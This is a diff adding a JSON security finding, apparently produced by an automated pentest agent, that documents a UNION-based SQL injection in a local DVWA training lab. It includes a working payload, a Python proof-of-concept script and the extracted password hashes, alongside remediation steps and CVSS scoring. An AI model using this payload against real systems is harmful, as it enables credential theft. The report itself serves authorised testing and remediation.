@@ -1,0 +1,43 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection in DVWA /vulnerabilities/sqli/ id parameter",
+    "severity": "medium",
+    "timestamp": "2026-12-11 07:39:35 UTC",
+    "description": "The `id` GET parameter on `/vulnerabilities/sqli/` is concatenated unsanitized into the backend MySQL query at security level Low. A UNION-based injection returns the entire `users` table, including every username and its MD5 password hash, in the HTTP response.",
+    "impact": "Full read access to the `users` table: all five accounts (admin, gordonb, 1337, pablo, smithy) were extracted in a single request, each with its password hash (e.g. admin → 5f4dcc3b5aa765d61d8327deb882cf99, the well-known MD5 of \"password\"). The MD5 hashes are trivially crackable, enabling complete account takeover of every user. The same injection primitive permits arbitrary additional queries against the database (schema enumeration, data modification), though only read-only extraction was demonstrated.",
+    "target": "http://host.docker.internal:4280",
+    "technical_analysis": "At security level Low the DVWA SQL Injection module takes the raw `id` GET parameter and interpolates it directly into the query without parameterization, escaping, or type casting — the underlying statement is effectively `SELECT first_name, last_name FROM users WHERE user_id = '$id'`. Because the injected value closes the string literal, an attacker appends a UNION SELECT whose two columns align with the two output columns (first_name, last_name) of the original query; the trailing `#` comments out the closing quote of the original literal. The result rows are then rendered verbatim into `<pre>` blocks inside the page's `vulnerable_code_area` div, giving a fully in-band, error-free extraction channel. The module also echoes the raw `id` value back into the response, confirming no input validation or sanitization is applied anywhere on the path from parameter to query.",
+    "poc_description": "1. Authenticate to DVWA with the lab credentials (admin/password) to obtain a valid PHPSESSID session cookie; security level is Low. 2. Send the benign baseline request GET /vulnerabilities/sqli/?id=1&Submit=Submit and observe a single row for user 1 (admin/admin). 3. Send the exploit request GET /vulnerabilities/sqli/?id=' UNION SELECT user, password FROM users%23&Submit=Submit — the leading quote terminates the original string literal, the UNION SELECT injects a second result set, and %23 (#) comments out the remainder of the original query. 4. Observe the HTTP 200 response returns five rows inside the vulnerable_code_area div, one per users-table account, with First name showing the username and Surname showing the password hash.",
+    "poc_script_code": "```python\nimport requests\n\nBASE = \"http://host.docker.internal:4280\"\nheaders = {\"Cookie\": \"PHPSESSID=306920688b7ae41f7e1f1d62c74c3fe9; security=low\"}\n\n# Baseline (benign control): returns one row, ID: 1 / First name: admin / Surname: admin\nrequests.get(f\"{BASE}/vulnerabilities/sqli/?id=1&Submit=Submit\", headers=headers)\n\n# Exploit: UNION SELECT user, password FROM users — %23 is URL-encoded '#'\nresponse = requests.get(\n    f\"{BASE}/vulnerabilities/sqli/?id=' UNION SELECT user, password FROM users%23&Submit=Submit\",\n    headers=headers,\n)\nprint(response.status_code)  # 200\n# Response body contains one <pre> block per users-table row:\n# <pre>ID: ' UNION SELECT user, password FROM users#<br />First name: admin<br />Surname: 5f4dcc3b5aa765d61d8327deb882cf99</pre>\n# ... gordonb, 1337, pablo, smithy follow\n```",
+    "remediation_steps": "Use parameterized queries (prepared statements) for all database access so user input is never interpolated into SQL text — for the `id` parameter specifically, bind it as an integer value rather than concatenating it into the query string. Validate the input at the boundary (the `id` parameter is a numeric user identifier, so reject non-integer values outright). Run the database connection under a least-privilege account that has only SELECT access to the tables the module needs, so a successful injection cannot read credentials from the `users` table or modify data. Replace unsalted MD5 password hashing with a modern adaptive hash (bcrypt, scrypt, or Argon2).",
+    "evidence": "Baseline benign request (proxy exchange 39): `GET /vulnerabilities/sqli/?id=1&Submit=Submit` → 200, returns exactly one row:\n\n```html\n<pre>ID: 1<br />First name: admin<br />Surname: admin</pre>\n```\n\nExploit request (proxy exchange 40): `GET /vulnerabilities/sqli/?id=' UNION SELECT user, password FROM users%23&Submit=Submit` → 200, returns all five rows of the `users` table with usernames and password hashes:\n\n```html\n<pre>ID: ' UNION SELECT user, password FROM users#<br />First name: admin<br />Surname: 5f4dcc3b5aa765d61d8327deb882cf99</pre>\n<pre>ID: ' UNION SELECT user, password FROM users#<br />First name: gordonb<br />Surname: e99a18c428cb38d5f260853678922e03</pre>\n<pre>ID: ' UNION SELECT user, password FROM users#<br />First name: 1337<br />Surname: 8d3533d75ae2c3966d7e0d4fcc69216b</pre>\n<pre>ID: ' UNION SELECT user, password FROM users#<br />First name: pablo<br />Surname: 0d107d09f5bbe40cade3de5c71e9e9b7</pre>\n<pre>ID: ' UNION SELECT user, password FROM users#<br />First name: smithy<br />Surname: 5f4dcc3b5aa765d61d8327deb882cf99</pre>\n```\n\nThe two requests differ only in the `id` value; the benign control returns a single legitimate row while the payload returns the entire credential set, confirming the database executed the injected UNION SELECT.",
+    "assumptions": "Requires an authenticated DVWA session (the lab owner supplied the admin/password credentials and this is the intended testing posture). Security level must be Low, which is the operator-chosen configuration of this lab. Read-only UNION SELECT was used; no application data was modified.",
+    "counterevidence": "Checked for controls that could have blocked exploitation and found none: the `id` parameter is accepted with no validation, type casting, or escaping (the raw payload string is echoed back verbatim in the response); no WAF or request filtering intercepted the classic UNION syntax; no CSRF token is required at Low level; and the query is built by string concatenation rather than a prepared statement. Honest constraints: the endpoint sits behind authentication (credentials were provided by the lab owner, so privileges_required is L, not N), and DVWA is a deliberately vulnerable training application configured to Low by its operator — the finding demonstrates the weakness class in that configured state rather than a production deployment defect.",
+    "confidence": "high",
+    "confidence_rationale": "Working PoC executed against the live target: the exploit request returned all five users-table rows with password hashes in the HTTP response, captured end-to-end in the proxy (exchanges 39 and 40).",
+    "severity_change_conditions": "Confirmation that the injected query can also modify data or that the endpoint is reachable without authentication (e.g. a session-bypass path) would raise severity; conversely, DVWA hardening above Low level, which parameterizes the query, would eliminate the finding at this endpoint.",
+    "fix_effort": "low",
+    "cvss": 6.5,
+    "cvss_breakdown": {
+      "attack_complexity": "L",
+      "attack_vector": "N",
+      "availability": "N",
+      "confidentiality": "H",
+      "integrity": "N",
+      "privileges_required": "L",
+      "scope": "U",
+      "user_interaction": "N"
+    },
+    "endpoint": "/vulnerabilities/sqli/",
+    "method": "GET",
+    "cwe": "CWE-89",
+    "http_exchange_ids": [
+      "40",
+      "39"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "558fc41c",
+    "agent_name": "SQLi Validation & Reporting"
+  }
+]
